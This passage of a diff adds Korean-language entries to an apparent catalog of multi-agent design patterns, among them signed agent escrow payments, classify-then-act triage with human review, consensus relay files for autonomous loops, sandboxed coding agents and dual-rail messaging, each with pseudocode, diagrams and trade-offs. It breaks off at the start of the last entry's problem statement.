+receipt = sign({hire_id, escrow_id, work_hash})
+post_receipt(receipt)
+
+// Hirer (or verifier) settles
+sign_and_post(release | refund, escrow_id)
+```
+
+```mermaid
+graph LR
+    P[Provider Agent] -- signed capability --> L[(Ledger)]
+    H[Hirer Agent] -- atomic hire: open_escrow + record_hire --> L
+    P -- signed receipt --> L
+    H -- signed release or refund --> L
+    L -- transfer --> P
+```
+
+### Problem
+
+자율 에이전트가 서로 작업 대가를 지불할 때 발견(신뢰할 가격으로 작업 가능한 제공자 찾기), 원자성(예산 예약과 hire 기록이 별도 호출이면 이중 지출이나 예산 미보류 발생), 책임성(작업 완료를 누가 증명하고 그 증명을 특정 지불 해제에 어떻게 연결할지)이 충돌함. 기존 수단은 일부만 다룸. 단순 송금은 원자성이 없고, 사람 oracle 기반 마일스톤 escrow는 에이전트 간에 확장되지 않으며, 청구 후 지불은 부인을 유발함. 따라서 발견, 지불 보류, 서명된 작업 증명을 하나로 묶는 좁은 흐름이 필요함.
+
+### Solution
+
+capability, escrow, receipt 세 객체 루프를 정형화하고 모든 객체에 서명하며 hire 단계를 원자적으로 만듦. Provider는 {service, price, provider_did, terms}를 서명해 공개하고, hiring agent는 escrow 개설과 hire 기록을 동시에 수행하는 서명된 envelope 하나를 제출하며 두 쓰기는 함께 성공하거나 함께 실패함. Provider는 작업 후 {hire_id, escrow_id, work_hash, provider_sig} 형태의 서명된 receipt를 반환하고 ledger에 게시함. 검증 정책에 따라 hiring agent(또는 자동 verifier)가 release 지시에 서명하면 provider에게 지급되고, refund 지시(분쟁/timeout)에 서명하면 hirer에게 반환됨. 상한이 있는 faucet으로 신규 에이전트에게 소액 잔액을 주어 cold-start 문제를 해결함. 모든 객체는 Ed25519(또는 동등) 서명을 가지며, ledger는 작업 여부를 판단하지 않고 hire 시 선언된 규칙에 맞는 서명자의 지시만 집행함.
+
+### When to use
+
+- 에이전트가 범위가 정해지고 검증 가능한 작업 단위에 대해 다른 에이전트에게 지불함
+- 예산 보류와 hire 기록이 서로 어긋나면 안 됨
+- 당사자들이 조직 간 신뢰 경계를 넘음
+
+### Avoid when
+
+- ledger가 다중 쓰기 트랜잭션을 지원하지 않음
+- 에이전트가 서명 키를 안전하게 관리할 수 없음
+- 작업을 검증하거나 분쟁 receipt를 판정할 주체가 없음
+
+### Trade-offs: Pros
+
+- 원자적 단계 하나로 '작업 완료, 예산 미보류'와 '예산 보류, hire 미기록' 경합 제거
+- 서명된 receipt로 신뢰된 제3자 공증 없이 부인 불가능한 작업 증명 생성
+- capability 목록이 기계 판독 가능한 가격을 제공해 LLM 흥정 불필요
+- release/refund가 선언적임: 검증 정책이 ledger 코드가 아닌 서명된 필드
+- 모든 상태 전이가 해당 당사자의 서명을 가지므로 조직 간 신뢰 경계를 넘어 동작
+
+### Trade-offs: Cons
+
+- 키 관리: 에이전트가 서명 키를 보유해야 하며 분실 시 자금이나 신원 상실
+- 작업 수행 여부는 여전히 ledger 밖의 문제. receipt는 provider의 주장만 증명하고 정확성은 증명하지 않으므로 작업 유형에 맞는 검증(schema, test, oracle)과 병행 필요
+- 원자적 hire에는 다중 쓰기 트랜잭션을 지원하는 ledger가 필요하며 순수 event-log 백엔드는 coordinator 필요
+- faucet 남용: cold-start 크레딧이 Sybil을 유발하므로 강하게 제한하고 일부는 봇에게 소진됨을 감수
+- 분쟁 해결이 가장 어려움. release/refund 기본 요소는 제공하지만 분쟁 receipt를 누가 판정할지는 이 패턴이 답하지 않는 거버넌스 문제
+
+---
+
+## Classify-Then-Act for Background Agents
+
+`classify-then-act-for-background-agents` · [View Original →](https://agentic-patterns.com/patterns/classify-then-act-for-background-agents/)
+
+> 각 task를 has-default, needs-intent, out-of-scope로 분류하고, has-default 작업만 sandbox에서 만든 뒤 사람 검토 queue에 올림.
+
+### Diagrams & Code
+
+```javascript
+def classify(task):
+    if grep(rejection_log, task.slug_or_keywords).count >= 3:
+        bucket = NEEDS_INTENT  # still surface the task; do not silently return
+    else:
+        bucket = triage(task)  # has-default | needs-intent | out-of-scope
+    if bucket not in {HAS_DEFAULT, NEEDS_INTENT, OUT_OF_SCOPE}:
+        bucket = NEEDS_INTENT  # malformed, unknown, or failed triage needs review
+    if bucket == HAS_DEFAULT:
+        build_in_sandbox(task)
+        lodge_for_review(task)
+    elif bucket == NEEDS_INTENT:
+        surface_for_human_decision(task)
+    return bucket
+```
+
+### Problem
+
+task 목록을 처리하는 background agent에는 양 극단에 두 가지 실패 방식이 있음. 모든 것을 확신하고 실행하면 아무도 원하지 않은 작업을 내보냄. 무엇이든 하기 전에 물으면 모호한 항목마다 멈추는 귀찮은 존재가 되고, 결국 사람이 agent에게 혼자 맡기지 않게 됨.
+
+### Solution
+
+모든 들어온 task를 다른 일보다 먼저 세 bucket 중 정확히 하나로 분류함. `has-default`는 명백히 올바른 동작이 있는 경우, `needs-intent`는 정말 모호해 사람 판단이 필요한 경우, `out-of-scope`는 agent의 일이 아닌 경우. `has-default` 작업만 만들되, sandbox에서 추측성으로 만들고 바로 적용하지 않고 review queue에 올려 사람이 승인한 뒤에만 반영함. 모든 거절은 짧은 decision record(task, 시도 내용, 거절 이유, 다음을 위한 교훈)로 기록하고, agent는 비슷한 task를 분류하기 전에 이를 grep함. 일치하는 거절이 3개 이상이면 네 번째 추측성 시도 대신 `needs-intent`로 강제 분류함. 명시적 사람 위임 mandate 안의 task만 이 loop에 들어오며, `has-default` label은 외부 side effect를 허가하지 않으므로 sandbox build에도 제한된 credential, 지출, network 권한이 필요함. `needs-intent` 항목은 관련 없는 준비된 task를 막지 않고, 지속되는 pending record와 함께 운영자의 평소 검토 경로에 표시함.
+
+### When to use
+
+- background agent가 다양한 형태의 task를 처리함
+- 완전 자율은 위험하지만 모든 것을 물으면 작업이 멈춤
+- 같은 거절된 아이디어가 계속 다시 나옴
+
+### Avoid when
+
+- 어떤 task가 agent 몫인지 정한 명시적 사람 위임 mandate가 없음
+- 평소 경로에서 review queue를 읽는 사람이 없음
+
+### Trade-offs: Pros
+
+- 순수 자율과 순수 질문이라는 두 실패 극단을 모두 피함
+- sandbox 후 review 단계 덕분에 잘못된 분류의 비용은 실제 실수가 아니라 버려지는 초안 하나
+- rejection log가 같은 나쁜 아이디어가 정해진 schedule로 다시 제안되는 것을 막음
+
+### Trade-offs: Cons
+
+- 이미 agent에 도달한 작업만 분류하며, agent가 처음에 task를 자기 몫으로 판단한 방법은 다루지 않음
+- 원 workspace에서는 주변의 self-discovery loop(scheduled agent가 자기 task 목록을 훑고 의도를 추론)가 실패함
+- `needs-intent` 질문이 평소 경로에서 아무도 읽지 않는 tracker 파일에 쌓여 13개가 답 없이 남았고, 각각 뒤의 task를 멈춤
+- 무인 runtime의 credential이 조용히 만료되어 약 5주 동안 cycle이 아무 결과 없이 돌았음
+- 두 실패 모두 classifier 주변의 권한·발견 계층 문제였고, self-discovery를 명시적 사람 위임 queue로 바꾸고 classifier, sandbox build, rejection log는 그대로 두어 해결함
+- 이 패턴은 바깥 권한 경계에 대한 별도의 의도적 설계가 여전히 필요한 시스템의 inner loop로 다뤄야 함
+
+---
+
+## Cross-Cycle Consensus Relay
+
+`cross-cycle-consensus-relay` · [View Original →](https://agentic-patterns.com/patterns/cross-cycle-consensus-relay/)
+
+> 각 루프 사이클이 구조화된 relay 문서를 읽고 작업을 수행한 뒤, 결정 사항, 미해결 질문, 단 하나의 다음 행동을 원자적으로 다시 기록함.
+
+### Diagrams & Code
+
+```bash
+# auto-loop.sh — the minimal autonomous loop
+# Claude Code has no --context flag; the relay document is inlined
+# into the prompt text (this matches the real auto-loop.sh mechanism)
+while true; do
+  # Each cycle reads the relay baton, executes, writes a new one
+  PROMPT="$(cat PROMPT.md)
+
+## Current Consensus (pre-loaded)
+$(cat memories/consensus.md)"
+  claude -p "$PROMPT"
+  sleep $CYCLE_INTERVAL
+done
+```
+
+```markdown
+# Relay Consensus
+
+## Last Updated
+
+2026-03-07T03:00:00Z
+
+## Current Phase
+
+Integration and validation in progress
+
+## What We Did This Cycle
+
+- Completed the deployment checklist for the worker service
+- Validated the retry path against the staging environment
+
+## Key Decisions Made
+
+- Standardized on a single relay schema for all cycles
+- Deferred load testing until the integration path is stable
+
+## Active Projects
+
+- worker-service: deployed to staging — next: add latency instrumentation
+- api-integration: in progress — next: finalize auth handoff
+
+## Metrics
+
+- Successful runs: 42
+- Failed runs: 3
+- Mean cycle time: 11m
+
+## Next Action
+
+Finish auth handoff between the scheduler and the API gateway
+
+## Open Questions
+
+- Should stalled-cycle detection trigger after 2 repeats or 3?
+```
+
+```bash
+# Write to temp first, then rename — prevents partial-write corruption
+cat > memories/.consensus.tmp << EOF
+$(generate_updated_consensus)
+EOF
+mv memories/.consensus.tmp memories/consensus.md
+```
+
+```markdown
+   ## Current Phase       # Where are we in the journey?
+   ## What We Did         # What happened? (recent history)
+   ## Key Decisions       # What was decided and why? (institutional memory)
+   ## Active Projects     # What's in flight? (state)
+   ## Next Action         # Single most important thing next cycle (directive)
+   ## Open Questions      # What's unresolved? (forward pressure)
+   
+```
+
+```bash
+   LAST_ACTION=$(grep "## Next Action" -A1 memories/consensus.md | tail -1)
+   PREV_ACTION=$(grep "## Next Action" -A1 memories/prev-consensus.md | tail -1 2>/dev/null || echo "")
+
+   if [ "$LAST_ACTION" = "$PREV_ACTION" ]; then
+     echo "CONVERGENCE RULE TRIGGERED: same next action twice — forcing direction change"
+     # Inject this signal into the prompt for the next cycle
+   fi
+   
+```
+
+```text
+   Read memories/consensus.md. This is your relay baton — it tells you what
+   was decided before you, and what you must do next. After completing your
+   work, update it with what you did, what you decided, and the next action
+   for the cycle after you.
+   
+```
+
+```text
+- Cycle 1: Brainstorm. End with top 3 ranked options.
+- Cycle 2: Pick #1. Run pre-mortem + validation. GO / NO-GO.
+- Cycle 3+: GO → ship artifacts. Discussion FORBIDDEN.
+- Same Next Action 2 consecutive cycles → stalled. Change direction now.
+- Every cycle after Cycle 2 MUST produce artifacts (files, deployments).
+```
+
+### Problem
+
+여러 사이클(몇 분, 몇 시간, 며칠)에 걸쳐 실행되는 자율 멀티 에이전트 루프는 사이클 사이에 컨텍스트, 결정, 다음 행동을 안정적으로 전달할 방법이 필요함. 메모리 내 상태는 크래시나 재시작 시 사라짐. 일반 checkpoint 파일은 무엇을 결정했는지, 왜 그랬는지, 다음은 무엇인지 같은 구조화된 추론을 담지 못함. 구조화된 relay가 없으면 이전 결정을 모르고 다시 시작하는 drift, 이미 정한 질문을 다시 논쟁하는 repetition, 수렴 신호 없이 결과물 없이 무한 반복하는 stall 문제가 생김.
+
+### Solution
+
+각 에이전트 사이클은 시작 시 consensus relay 문서를 읽고, 작업을 수행한 뒤, 끝에서 갱신된 consensus 문서를 기록함. 이 문서는 단순 checkpoint가 아니라 현재 단계, 완료한 행동, 유효한 결정, 미해결 질문, 다음 사이클의 가장 중요한 단 하나의 next action을 담는 구조화된 인계 문서임. relay 문서는 임시 파일에 쓴 뒤 원자적으로 rename하여 부분 쓰기 손상을 막음. 모든 필드는 단순 로그가 아닌 의도적인 relay 신호임. 같은 Next Action이 연속 N 사이클 반복되면 정체로 보고 방향 전환을 강제하는 수렴 감지를 추가할 수 있음. 사이클별 로그와 에이전트별 출력은 logs/, docs/<role>/에 분리하고 consensus는 아카이브가 아닌 relay로 유지함.
+
+### When to use
+
+- 자율 에이전트 루프가 여러 사이클, 몇 시간 또는 며칠에 걸쳐 실행되는 경우
+- 컨텍스트와 결정이 크래시와 재시작 후에도 유지되어야 하는 경우
+- 에이전트가 이미 정한 질문을 다시 논쟁하거나 결과물 없이 멈추는 경우
+
+### Avoid when
+
+- 약 1분에 1사이클보다 빠른 고빈도 루프
+- 한 사이클로 끝나는 단일 세션 작업
+- 파일에 넣으면 안 되는 secret이 상태에 포함되는 경우
+
+### Trade-offs: Pros
+
+- 크래시, 재시작, 긴 중단 후에도 에이전트가 전체 컨텍스트로 재개
+- 구조화된 relay로 사이클 간 컨텍스트 drift 방지
+- 미해결 질문이 앞으로 나아가는 압력을 만들어 사이클 정체 방지
+- 수렴 규칙을 relay 문서에 직접 기록 가능
+- 사람이 읽을 수 있어 누구나 relay를 보고 워크플로 상태 파악 가능
+- Git 친화적이어서 diff로 사이클 간 변경 사항을 정확히 확인 가능
+
+### Trade-offs: Cons
+
+- 스키마 규율 필요, 구조가 나쁜 relay 문서는 에이전트 추론 품질을 떨어뜨림
+- relay가 시간이 지나며 커져 오래된 결정의 주기적 요약/아카이브 필요
+- 단일 파일 relay는 고빈도 루프(>1 cycle/minute)에서 병목
+- 컨텍스트 윈도 한계가 relay 크기를 제한
+- 민감한 상태(API key, credential)는 relay 파일에 절대 기록하면 안 됨
+
+---
+
+## Cross-Domain Agent Conflict Resolution
+
+`cross-domain-agent-conflict-resolution` · [View Original →](https://agentic-patterns.com/patterns/cross-domain-agent-conflict-resolution/)
+
+> 독립 도메인 에이전트들의 권고를 교차 참조하고, 공유 리소스에서의 충돌을 감지하며, policy-as-code로 해결하는 조정 계층.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    A[Domain Agent 1] --> D[Conflict Detector]
+    B[Domain Agent 2] --> D
+    C[Domain Agent N] --> D
+    D --> E[Policy Engine]
+    E -->|policy match| F[Resolved Outcome]
+    E -->|no match| G[Priority Ladder / LLM Arbitration]
+    G --> F
+    F --> H[Drift Monitor vs. Baseline]
+```
+
+### Problem
+
+팀들이 같은 환경이나 데이터셋에 대해 여러 독립 도메인 에이전트(예: 비용 최적화, 안정성, 컴플라이언스, 성능 에이전트)를 함께 운영하는 일이 늘어남. 각 에이전트는 자기 도메인에서는 유능하지만 서로의 존재를 모름. 그 결과 한 에이전트는 비용 절감을 위해 유휴 리소스 해제를, 다른 에이전트는 같은 리소스에 이중화 추가를, 또 다른 에이전트는 확장을 권고하는 조용한 충돌이 발생함. 권고를 개별적으로 실행(예: auto-remediation)하면 thrashing, 낭비, 해로운 변경이 생기고 충돌 원인이나 어떤 권고가 이겨야 했는지에 대한 기록도 남지 않음.
+
+### Solution
+
+도메인 에이전트 위에 도메인 평가를 직접 하지 않는 조정/거버넌스 계층을 둠. 첫째, 각 에이전트의 출력을 공유 리소스 식별자 기준의 구조화된 findings/recommendations로 수집함. 둘째, 리소스 ID로 권고를 교차 참조해 충돌을 감지하고("mesh" 평가 단계) 권고별 composite priority score를 계산함. 셋째, 하드코딩된 if/else 대신 policy-as-code(예: OPA/Rego, 내장 rule engine)로 충돌을 해결해 거버넌스 규칙을 명시적이고 버전 관리되며 감사 가능하게 만들고, 일치하는 정책이 없을 때만 도메인 우선순위 계층이나 LLM 중재로 대체함. 넷째, 새 평가를 이전 baseline과 비교해 위험 수준, KPI, 권고 결과가 크게 변하면 drift로 표시함.
+
+### When to use
+
+- 여러 도메인 에이전트가 같은 리소스를 평가하거나 조작하는 경우
+- 상충하는 권고에 재무, 운영, 컴플라이언스 비용이 따르는 경우
+- 어떤 권고가 왜 채택되었는지 감사 가능한 기록이 필요한 경우
+
+### Avoid when
+
+- 하나의 에이전트만 리소스를 다루는 경우
+- 에이전트들이 공통 리소스 식별자 체계를 공유하지 않는 경우
+
+### Trade-offs: Pros
+
+- 충돌이 서로 조용히 덮어쓰거나 정해지지 않은 순서로 실행되는 대신 드러나고 감사 가능해짐
+- 거버넌스 로직이 흩어진 애플리케이션 코드 대신 버전 관리되고 리뷰 가능한 정책 파일에 위치함
+- 중재 로직 변경 없이 정책/매핑 추가만으로 새 도메인 추가 가능
+
+### Trade-offs: Cons
+
+- 각 에이전트가 독립 실행할 때보다 조정 단계와 지연이 추가됨
+- 독립적인 에이전트 팀들 간에 공유 리소스 식별자 체계를 위한 초기 투자가 필요함
+- 정책 커버리지를 계속 유지해야 함. 오래되거나 누락된 정책은 명시적 규칙보다 감사성이 낮은 약한 휴리스틱(priority ladder/LLM)으로 대체됨
+
+---
+
+## Custom Sandboxed Background Agent
+
+`custom-sandboxed-background-agent` · [View Original →](https://agentic-patterns.com/patterns/custom-sandboxed-background-agent/)
+
+> sandboxed dev environment에서 실행하고, WebSocket으로 진행 상황을 스트리밍하며, compiler와 test 피드백으로 반복 개선하는 사내 background coding agent 구축
+
+### Diagrams & Code
+
+```mermaid
+flowchart TD
+    subgraph Client["Developer's Machine"]
+        UI[Web UI / CLI]
+    end
+
+    subgraph Infrastructure["Company Infrastructure"]
+        Svc[Agent Service]
+        Sandbox[Sandboxed Dev Environment<br/>Modal / OpenCode]
+        VCS[Git / Version Control]
+    end
+
+    UI -->|"WebSocket: Send Prompt"| Svc
+    UI <-->|"WebSocket: Real-time Stream<br/>stdout/stderr"| Svc
+    Svc -->|"Spin up sandbox"| Sandbox
+    Sandbox <-->|"Read/Write Files"| VCS
+
+    Sandbox -->|"Iterate on compiler/linter/test feedback"| Sandbox
+
+    Sandbox -->|"Final PR/Result"| Svc
+    Svc -->|"Notification"| UI
+```
+
+### Problem
+
+Devin, Claude Code, Cursor 같은 기성 coding agent는 너무 범용적이라 회사별 개발 환경, 도구, 워크플로와 깊게 통합되지 않음. 또한 특정 모델 provider에 묶여 유연성이 떨어지고, 내부 인프라·private repo·사내 도구에 접근 불가. 회사에는 자체 개발 환경에서 동작하고, compiler·linter·test의 닫힌 피드백 루프로 반복하며, 진행 상황을 실시간으로 보여 주고, 필요 시 provider를 바꿀 수 있는 model-agnostic agent가 필요.
+
+### Solution
+
+개발자와 동일한 sandboxed 환경에서 실행하는 custom background agent 구축. Modal 같은 인프라로 codebase, dependency, dev tool을 갖춘 임시 sandbox를 만들고 production과 격리. WebSocket으로 stdout/stderr를 실시간 스트리밍하고 prompt와 상태를 양방향으로 주고받음. compiler 오류, linter 경고, test 실패 같은 machine-readable 피드백으로 1회성 구현이 아닌 반복 개선 수행. pluggable interface로 여러 frontier model을 지원하고, 내부 도구·private repo·internal API·문서와 깊게 통합. 보안을 위해 egress 차단(default-deny), pattern 기반 allow/deny 도구 권한, timeout·리소스 상한·권한 제한, 모든 agent 행동의 audit logging 적용.
+
+### When to use
+
+- 기성 agent가 내부 도구, private repo, 워크플로와 통합 불가
+- provider 전환을 위한 model-agnostic 인프라 필요
+- 개발자가 agent 진행 상황을 실시간으로 확인할 필요
+
+### Avoid when
+
+- 기성 agent가 이미 일반 작업을 충분히 처리
+- sandbox와 WebSocket 인프라를 구축·유지할 devops 역량 부족
+
+### Trade-offs: Pros
+
+- 회사별 도구와 워크플로와의 깊은 통합
+- model 유연성, 단일 provider 종속 없음
+- agent 진행 상황과 중간 단계의 실시간 가시성
+- 개발자와 동일한 환경에서 작업
+- 스택에 맞춘 custom 피드백 루프
+
+### Trade-offs: Cons
+
+- 엔지니어링 부담, 인프라 구축·유지 필요
+- 보안 고려 사항, agent에 repo와 credential 접근 필요
+- 지속적 유지보수, SaaS와 달리 운영 부담을 직접 짐
+- devops 전문성 필요, sandbox 관리와 websocket 확장
+
+---
+
+## Declarative Multi-Agent Topology Definition
+
+`declarative-multi-agent-topology-definition` · [View Original →](https://agentic-patterns.com/patterns/declarative-multi-agent-topology-definition/)
+
+> agents, flows, gates, hooks, group chats를 하나의 topology 파일에 선언적으로 정의함. 그다음 어떤 agentic framework에도 맞는 플랫폼별 설정으로 컴파일함.
+
+### Diagrams & Code
+
+```text
+topology code-review {
+  agent reviewer {
+    model "claude-sonnet"
+    role "Review pull requests for correctness and style"
+    tools [grep, read_file]
+  }
+
+  agent security {
+    model "claude-sonnet"
+    role "Check for security vulnerabilities"
+    tools [grep, semgrep]
+  }
+
+  agent summarizer {
+    model "claude-haiku"
+    role "Produce a concise review summary"
+  }
+
+  flow fan-out {
+    start -> [reviewer, security]  // parallel
+    [reviewer, security] -> summarizer  // fan-in
+  }
+
+  gate human-approval {
+    after summarizer
+    type human
+    prompt "Approve this review before posting?"
+  }
+}
+```
+
+```mermaid
+graph TD
+  A[".at topology file"] --> B[Parser / AST]
+  B --> C1[Platform A config]
+  B --> C2[Platform B config]
+  B --> C3[Platform C config]
+  B --> D[Visual diagram]
+```
+
+### Problem
+
+지금의 multi-agent 시스템은 명령형으로 연결함. framework마다 SDK, 설정 형식, orchestration 기본 요소가 다름. 그래서 vendor lock-in이 생기고, topology가 코드에 묻혀 보이지 않음. 단일 진실 공급원이 없어 리팩터링과 감사가 어렵고, 팀은 같은 패턴을 프로젝트와 framework마다 다시 구현함.
+
+### Solution
+
+전용 문법으로 multi-agent topology 전체를 하나의 선언적 파일에 정의함. 파일은 시스템이 무엇인지 설명하고, compiler가 각 플랫폼에서 어떻게 실행할지 생성함. 핵심 요소는 Agents(이름, model, 역할, tools, 제약), Flows(pipeline, fan-out, fan-in, cycle), Gates(사람, 자동, 조건부 승인 지점), Hooks(pre-run, post-run, on-error), Group chats(차례 규칙이 있는 대화)임. compiler는 topology를 AST로 파싱하고 CLI agent용 설정, SDK용 실행 코드, 문서용 다이어그램을 출력함. topology 파일은 버전 관리에 넣고, 실행 전에 다이어그램으로 그래프를 확인함.
+
+### When to use
+
+- 같은 multi-agent topology를 둘 이상의 framework에서 실행해야 할 때
+- agent 그래프가 흩어진 glue code 속에 숨어 있을 때
+- 팀이 프로젝트마다 pipeline, fan-out, gate scaffolding을 반복할 때
+
+### Avoid when
+
+- 선언적 레이어로 표현할 수 없는 플랫폼 전용 기능이 필요할 때
+- multi-agent topology가 없는 단순한 단일 agent일 때
+
+### Trade-offs: Pros
+
+- 이식성: 하나의 정의로 여러 framework에서 동작하고, orchestration 로직을 다시 쓰지 않고 플랫폼 전환 가능
+- 가독성: 전체 agent 그래프를 한 파일에서 보므로 리뷰와 온보딩이 빠름
+- 패턴 재사용: pipeline, debate, supervisor를 조합 가능한 블록으로 사용
+- 감사 가능성: gates, 권한, flows가 명시적이고 버전 관리에서 diff 가능
+
+### Trade-offs: Cons
+
+- 추상화 비용: 모든 플랫폼 전용 기능을 드러낼 수 없어 escape hatch나 확장이 필요함
+- 문법 학습 부담: 팀이 새 문법을 배워야 함
+- compiler 충실도: 각 binding이 기본 요소를 플랫폼 기능에 정확히 매핑해야 하며 대상마다 다름
+- 초기 생태계: 아직 제안 단계이며 2026년 10월 기준 framework 간 agent topology 표준이 없음
+
+---
+
+## Design-Time File Partition as Concurrency Control
+
+`design-time-file-partition` · [View Original →](https://agentic-patterns.com/patterns/design-time-file-partition/)
+
+> 각 task가 쓸 모든 경로를 선언함. 겹치는 task에는 blocking dependency를 걸어, 공유 checkout에서 서로 겹치지 않는 작업만 동시에 실행함.
+
+### Diagrams & Code
+
+```javascript
+for each task in plan:
+    task.owns = intended edits
+             ∪ generated outputs of those edits   # lockfiles, codegen, snapshots, rendered docs
+             ∪ repo-wide files the task will touch # changelog, index, tracker checkpoint
+for (a, b) in pairs(tasks):
+    if overlap(a.owns, b.owns): add_edge(b blocked_by a)
+ready = tasks with no unresolved blockers   # only disjoint work is claimable
+```
+
+### Problem
+
+같은 repository를 작업하는 여러 headless coding agent가 파일에서 충돌함. 흔한 해결책은 agent별 worktree(디스크와 build cache 중복, merge-back 부담) 또는 agent 간 런타임 조정 채널(구성 요소 증가, token 소모 중 협상)임. 둘 다 실제 실패 원인을 다루지 못함. 원인은 동시에 실행하면 안 되는 두 task가 모두 ready로 표시된 것임.
+
+### Solution
+
+동시성은 실행할 때가 아니라 작업을 나눌 때 결정함. 각 task는 소유하는 경로, 즉 편집할 파일뿐 아니라 쓸 파일 전체를 선언함. 소유가 겹치는 두 task에는 blocking dependency edge를 걸어 queue가 둘을 동시에 내주지 않게 하고, 겹치지 않는 task는 하나의 공유 checkout에서 병렬 실행함. 소유 범위에는 생성 파일, 저장소 전체 파일(changelog, version 파일 등), formatter 같은 도구 부수 효과를 포함하고, 무관한 문제는 그 자리에서 고치지 않고 새 task로 등록함. .git/은 파일 분할로 나뉘지 않으므로 index와 commit을 공유 lock으로 직렬화하고, 소유 경로만 commit함. 쓰기를 중재하거나 저장소 전체 작업을 직렬화할 수 없으면 격리된 worktree를 쓰거나 task 전체를 직렬화함.
+
+### When to use
+
+- 여러 headless agent가 공유 checkout에서 한 repository를 작업할 때
+- agent별 worktree나 clone이 디스크나 build cache 면에서 너무 비쌀 때
+- 덮어쓴 파일, 중복 수정, 깨진 생성 산출물로 충돌이 나타날 때
+
+### Avoid when
+
+- agent가 한 번에 하나만 돌거나 서로 무관한 repository를 작업할 때
+- task를 시작 전에 예측 가능한 경로 집합으로 한정할 수 없을 때
+
+### Trade-offs: Pros
+
+- agent 간 protocol이 필요 없음
+- repository당 공유 checkout 하나만 사용
+- 충돌을 사후 감지하지 않고 dispatch 전에 막음
+- dependency 그래프가 두 task를 직렬화한 이유의 기록 역할도 함
+
+### Trade-offs: Cons
+
+- planner가 코드 구조와 build 부수 효과를 잘 알아야 정직한 소유 목록을 쓸 수 있음
+- 모호한 task는 두 worker가 같은 문제를 고치게 만듦
+- 과도한 분할은 병렬 가능한 작업을 직렬화하고, 부족한 분할은 충돌을 다시 부름
+- 선언 범위 밖 쓰기 자체는 막지 못하며 쓰기 중재, task 격리, task 전체 직렬화가 필요함
+- task가 같은 파일을 동시에 정말 필요로 하면 직렬화하거나 파일을 나눠야 함
+
+---
+
+## Deterministic Zero-LLM Orchestration
+
+`deterministic-zero-llm-orchestration` · [View Original →](https://agentic-patterns.com/patterns/deterministic-zero-llm-orchestration/)
+
+> 결정론적 코드 orchestrator가 목표를 나누고, 병렬 coding agent를 실행하고, 테스트로 검증하고, commit함. LLM token은 한 번의 목표 분해에만 씀.
+
+### Diagrams & Code
+
+```text
+Goal → Decompose (one LLM call) → Assign to parallel agents → Verify (tests) → Commit
+```
+
+```bash
+# Single goal → parallel agents → verified commits
+bernstein -g "Add JWT auth with refresh tokens, tests, and API docs"
+
+# Fully LLM-free: execute a plan file directly, skipping LLM planning
+bernstein run plan.yaml
+
+# Initialize a project, watch a run, stop it
+bernstein init
+bernstein live
+bernstein stop
+```
+
+### Problem
+
+multi-agent coding 시스템은 보통 조정에 LLM token을 씀. 어떤 agent가 무엇을 할지 정하고, task를 라우팅하고, 결과를 병합함. 이 조정 오버헤드는 필요 없는 곳에 비용, 지연, 비결정성을 더함.
+
+### Solution
+
+orchestrator를 조정에 LLM token을 거의 쓰지 않는 결정론적 Python 코드로 유지함. 분해는 LLM 호출 한 번으로 하고, 그 뒤의 할당, 검증, git은 모두 일반 코드로 처리함. 흐름은 Goal → Decompose(LLM 호출 1번) → 병렬 agent 할당 → Verify(tests) → Commit임. 완전히 LLM 없는 경로가 필요하면 plan 파일을 직접 쓰고 bernstein run plan.yaml로 실행함. 구현 선택은 LLM router 없음, janitor process의 테스트 기반 검증, agent별 Git worktree 격리, 테스트 회귀 시 멈추는 circuit breaker임. agent는 코드 생성, 문제 해결, 구현 결정만 담당함.
+
+### When to use
+
+- multi-agent coding 시스템이 라우팅과 조정에 token을 쓸 때
+- 프로젝트 구조가 규칙 기반 계획을 할 만큼 잘 정의되어 있을 때
+- 같은 목표가 같은 task 분해를 만들기를 원할 때
+
+### Avoid when
+
+- 모호한 목표를 나누는 데 LLM 판단이 필요할 때
+- 새로운 유형의 task에 적응형 라우팅이 필요할 때
+
+### Trade-offs: Pros
+
+- 예측 가능한 조정 비용: 설정 시 LLM 호출 1번 후 일반 Python, 직접 쓴 plan 파일이면 0
+- 결정론적 동작: 같은 목표가 같은 task 분해를 만듦
+- 빠른 반복: 다음 할 일을 LLM이 정하기를 기다리지 않음
+- Claude Code, Codex CLI, Gemini CLI, Qwen 같은 이기종 agent 지원
+
+### Trade-offs: Cons
+
+- 경직된 분해: LLM 판단이 필요한 모호한 목표를 다루지 못함
+- 규칙 기반 계획을 위해 잘 정의된 프로젝트 구조가 필요함
+- 새로운 task 유형에는 LLM 라우팅 orchestration보다 적응력이 낮음
+
+---
+
+## Dual-Rail Message Delivery
+
+`dual-rail-message-delivery` · [View Original →](https://agentic-patterns.com/patterns/dual-rail-message-delivery/)
+
+> 모든 에이전트 간 메시지를 하나의 진입점에서 두 개의 독립 채널로 동시 전송, rail 간 불일치 시 알림, 완료 확인에 ACK 요구.
+
+### Diagrams & Code
+
+```javascript
+send(msg):
+    envelope = common_envelope(msg)         # inline-safe, referenced, or encrypted
+    id = stable_id(envelope)                # SAME id on both rails enables deduplication
+    a  = try(file_rail.append(id, envelope))
+    b  = try(chat_rail.post(id, envelope))
+
+    if not (a or b): raise HardFailure      # both rails dead => fail loudly, never silently
+    if not a: alert("rail A degraded")      # partial delivery still succeeded,
+    if not b: alert("rail B degraded")      # but health is reported separately
+    ledger.record(id, sent_on=[a, b], acked=False)
+
+receive():
+    for id, envelope in dedupe_by_id(file_rail.poll() + chat_rail.poll()):
+        msg = resolve_and_verify(envelope)
+        handle_once(id, msg)                # handler MUST be idempotent: both copies may arrive
+        send_ack(id)                        # through the same dual-rail entry point
+
+chase():                                    # "sent" is not "done"
+    for id in ledger.unacked_past_sla():
+        reping(id) or escalate_to_human(id)
+```
+
+```mermaid
+graph TD
+    S[Agent on machine A] -->|single entry point| E{bus_send}
+    E --> R1[Rail A: file mailbox on synced folder]
+    E --> R2[Rail B: group chat]
+    R1 --> D[Dedup by stable message id]
+    R2 --> D
+    R2 -.human-readable.-> H[Humans watching the same chat]
+    D --> X[Agent on machine B: handle + ACK]
+    X -->|ACK msg-id| L[Ledger: delivered vs done]
+    L -->|silence past SLA| C[Chase, then escalate]
+```
+
+### Problem
+
